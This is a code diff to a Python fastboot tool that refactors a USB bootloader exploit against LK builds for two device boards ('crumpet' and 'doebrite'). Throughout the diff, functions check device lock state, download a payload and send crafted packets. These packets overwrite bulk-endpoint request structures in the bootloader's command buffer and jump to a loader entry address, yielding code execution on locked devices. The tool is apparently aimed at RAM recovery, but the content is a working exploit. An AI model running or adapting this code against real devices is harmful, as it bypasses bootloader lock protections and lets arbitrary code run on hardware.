@@ -9,6 +9,8 @@ import time
 import usb.core
 import usb.util
 
+import lk_profiles
+
 VID, PID = 0x0BB4, 0x0C01
 INTERFACE, EP_OUT, EP_IN, PACKET_SIZE = 0, 0x01, 0x81, 512
 COMMAND_BUFFER = 0x41E44700
@@ -16,13 +18,13 @@ BULK_OUT_EP = 0x41E45EC8
 FAKE_STATE = COMMAND_BUFFER + 0x100
 FAKE_REQUEST = COMMAND_BUFFER + 0x140
 FAKE_COUNT = 0x41
-EXPECTED_LK_BUILD = "6f7225e-20230407_002912"
-EXPECTED_DOEBRITE_LK_BUILD = "6f7225e-20230406_233331"
+EXPECTED_LK_BUILD = lk_profiles.DEFAULT_BUILD["crumpet"]
+EXPECTED_DOEBRITE_LK_BUILD = lk_profiles.DEFAULT_BUILD["doebrite"]
 SUPPORTED_PRODUCTS = {
-    "OKAYCRUMPET": ("crumpet", EXPECTED_LK_BUILD),
-    "OKAYDOEBRITE": ("doebrite", EXPECTED_DOEBRITE_LK_BUILD),
+    "OKAYCRUMPET": ("crumpet", lk_profiles.supported_builds("crumpet")),
+    "OKAYDOEBRITE": ("doebrite", lk_profiles.supported_builds("doebrite")),
 }
-LOADER_ENTRY_THUMB = 0x41E1D585
+LOADER_ENTRY_THUMB = lk_profiles.default_profile("crumpet").symbol("loader_entry_thumb")
 
 
 def sha256(data: bytes) -> str:
@@ -182,21 +184,28 @@ def getvar_all(device=None, timeout_ms=5000):
 
         entry = SUPPORTED_PRODUCTS.get(okay_product)
         board = None
+        builds = ()
+        profile = None
         expected_build = None
         supported = False
         reason = None
+        if entry is not None:
+            board, builds = entry
+            try:
+                profile = lk_profiles.get_profile(lk_build, board)
+            except ValueError:
+                profile = None
+            expected_build = profile.build if profile is not None else builds[0]
         if desynced:
             reason = f"Fastboot session desynchronized ({status})"
         elif entry is None:
             reason = f"Unsupported Fastboot product: {raw_product!r}"
+        elif profile is None:
+            reason = f"Unsupported {board} LK build: {lk_build!r} (supported: {', '.join(builds)})"
+        elif unlock_status != "false":
+            reason = f"Locked-device gate not satisfied: unlock_status={unlock_status!r} (expected 'false')"
         else:
-            board, expected_build = entry
-            if lk_build != expected_build:
-                reason = f"Unsupported {board} LK build: {lk_build!r} (expected {expected_build!r})"
-            elif unlock_status != "false":
-                reason = f"Locked-device gate not satisfied: unlock_status={unlock_status!r} (expected 'false')"
-            else:
-                supported = True
+            supported = True
 
         return {
             "getvar_all_status": status,
@@ -209,6 +218,7 @@ def getvar_all(device=None, timeout_ms=5000):
             "unlock_status": unlock_status,
             "board": board,
             "expected_lk_build": expected_build,
+            "supported_lk_builds": list(builds),
             "ram_recovery_supported": supported,
             "unsupported_reason": reason,
         }
@@ -255,13 +265,18 @@ def detect_board():
     entry = SUPPORTED_PRODUCTS.get(product)
     if entry is None:
         raise RuntimeError(f"Unsupported Fastboot product: {product!r}")
-    board, expected_build = entry
-    if lk_build != "OKAY" + expected_build:
-        raise RuntimeError(f"Unexpected {board} LK build: {lk_build!r} (expected OKAY{expected_build})")
-    return board, {"product": product, "lk_build_desc": lk_build, "unlock_status": unlock, "board": board}
+    board, builds = entry
+    try:
+        profile = lk_profiles.get_profile(lk_build, board)
+    except ValueError:
+        raise RuntimeError(
+            f"Unsupported {board} LK build: {lk_build!r} (supported: {', '.join(builds)})"
+        ) from None
+    return board, {"product": product, "lk_build_desc": lk_build, "lk_build": profile.build,
+                   "unlock_status": unlock, "board": board}
 
 
-def gates(device, bundle_size, expected_product=None):
+def gates(device, bundle_size, expected_product=None, expected_lk_build=None):
     result = {
         "product": read_only_exchange(device, b"getvar:product"),
         "unlock_status": read_only_exchange(device, b"getvar:unlock_status"),
@@ -271,19 +286,34 @@ def gates(device, bundle_size, expected_product=None):
     entry = SUPPORTED_PRODUCTS.get(result["product"])
     if entry is None:
         raise RuntimeError(f"Product gate failed: {result['product']!r}")
-    board, expected_build = entry
+    board, builds = entry
     if expected_product is not None and result["product"] != "OKAY" + expected_product.upper():
         raise RuntimeError(
             f"Product gate failed: bundle expects {expected_product.upper()!r}, got {result['product']!r}"
         )
     if result["unlock_status"] != "OKAYfalse":
         raise RuntimeError(f"Locked-device gate failed: {result['unlock_status']!r}")
-    if result["lk_build_desc"] != "OKAY" + expected_build:
-        raise RuntimeError(f"Unexpected LK build: {result['lk_build_desc']!r}")
+    actual_build = lk_profiles.normalize_build(result["lk_build_desc"])
+    if actual_build not in builds:
+        raise RuntimeError(
+            f"Unexpected LK build: {result['lk_build_desc']!r} (supported: {', '.join(builds)})"
+        )
+    if expected_lk_build is not None:
+        expected = lk_profiles.normalize_build(expected_lk_build)
+        if expected not in builds:
+            raise RuntimeError(
+                f"Unexpected LK build: bundle manifest {expected_lk_build!r} is not supported for {board}"
+            )
+        if actual_build != expected:
+            raise RuntimeError(
+                f"Unexpected LK build: connected {result['lk_build_desc']!r} does not match "
+                f"bundle LK {expected!r}"
+            )
     maximum = int(result["max_download_size"][4:], 0)
     if maximum < bundle_size:
         raise RuntimeError(f"Bundle {bundle_size:#x} exceeds maximum {maximum:#x}")
     result["board"] = board
+    result["lk_build"] = actual_build
     result["max_download_size_bytes"] = maximum
     return result
 
@@ -305,38 +335,56 @@ def download(device, payload):
             "terminal": terminal, "chunks": chunks}
 
 
-def loader_packets(entry_thumb=LOADER_ENTRY_THUMB):
+def loader_packets(entry_thumb=None, profile=None):
+    profile = profile or lk_profiles.default_profile("crumpet")
+    if entry_thumb is None:
+        entry_thumb = profile.symbol("loader_entry_thumb")
     if not entry_thumb & 1:
         raise ValueError("LK loader target must be a Thumb address")
-    packets = [bytearray(PACKET_SIZE) for _ in range(12)]
+    command_buffer = profile.symbol("command_buffer")
+    bulk_out_ep = profile.symbol("bulk_out_ep")
+    fake_state = command_buffer + 0x100
+    fake_request = command_buffer + 0x140
+    packet_index, out_offset = divmod(bulk_out_ep - command_buffer, PACKET_SIZE)
+    if out_offset + 0x18 > PACKET_SIZE:
+        raise ValueError("Unexpected bulk endpoint layout for this LK")
+    packet_count = max(12, packet_index + 1)
+    packets = [bytearray(PACKET_SIZE) for _ in range(packet_count)]
     set_u32 = lambda packet, offset, value: struct.pack_into("<I", packet, offset, value)
-    set_u32(packets[0], FAKE_STATE - COMMAND_BUFFER + 0x14, FAKE_COUNT)
-    set_u32(packets[0], FAKE_REQUEST - COMMAND_BUFFER + 4, FAKE_COUNT)
-    set_u32(packets[0], FAKE_REQUEST - COMMAND_BUFFER + 8, entry_thumb)
-    out_offset = BULK_OUT_EP - (COMMAND_BUFFER + 11 * PACKET_SIZE)
-    if out_offset != 0x1C8:
-        raise ValueError("Unexpected bulk endpoint offset for this LK")
-    set_u32(packets[-1], out_offset, FAKE_STATE)
-    set_u32(packets[-1], out_offset + 8, FAKE_REQUEST)
-    set_u32(packets[-1], out_offset + 0x14, 0)
+    set_u32(packets[0], fake_state - command_buffer + 0x14, FAKE_COUNT)
+    set_u32(packets[0], fake_request - command_buffer + 4, FAKE_COUNT)
+    set_u32(packets[0], fake_request - command_buffer + 8, entry_thumb)
+    set_u32(packets[packet_index], out_offset, fake_state)
+    set_u32(packets[packet_index], out_offset + 8, fake_request)
+    set_u32(packets[packet_index], out_offset + 0x14, 0)
     return [bytes(packet) for packet in packets]
 
 
-def exploit_transfers(entry_thumb=LOADER_ENTRY_THUMB):
-    packets = loader_packets(entry_thumb)
+def exploit_transfers(entry_thumb=None, profile=None):
+    packets = loader_packets(entry_thumb, profile)
     return packets[:8] + [b"".join(packets[8:])]
 
 
-def execute_bundle(payload, entry_thumb=LOADER_ENTRY_THUMB, expected_product=None):
+def execute_bundle(payload, entry_thumb=None, expected_product=None, expected_lk_build=None):
     device = open_fastboot()
-    result = {"success": False, "phase": "gates", "entry_thumb": hex(entry_thumb),
+    result = {"success": False, "phase": "gates",
+              "entry_thumb": hex(entry_thumb) if entry_thumb is not None else None,
               "persistent_operations": []}
     try:
-        result["baseline_fastboot"] = gates(device, len(payload), expected_product=expected_product)
+        baseline = gates(device, len(payload), expected_product=expected_product,
+                         expected_lk_build=expected_lk_build)
+        result["baseline_fastboot"] = baseline
+        board = baseline.get("board") or expected_product
+        profile = lk_profiles.get_profile(baseline.get("lk_build") or baseline.get("lk_build_desc", ""), board)
+        if entry_thumb is None:
+            entry_thumb = profile.symbol("loader_entry_thumb")
+        result["board"] = board
+        result["lk_build"] = profile.build
+        result["entry_thumb"] = hex(entry_thumb)
         result["phase"] = "download"
         result["download"] = download(device, payload)
         result["phase"] = "exploit_transfers"
-        transfers = exploit_transfers(entry_thumb)
+        transfers = exploit_transfers(entry_thumb, profile)
         for index, packet in enumerate(transfers, 1):
             write_exact(device, packet, f"exploit_transfer_{index}", timeout_ms=2000)
             result["last_exploit_transfer"] = index
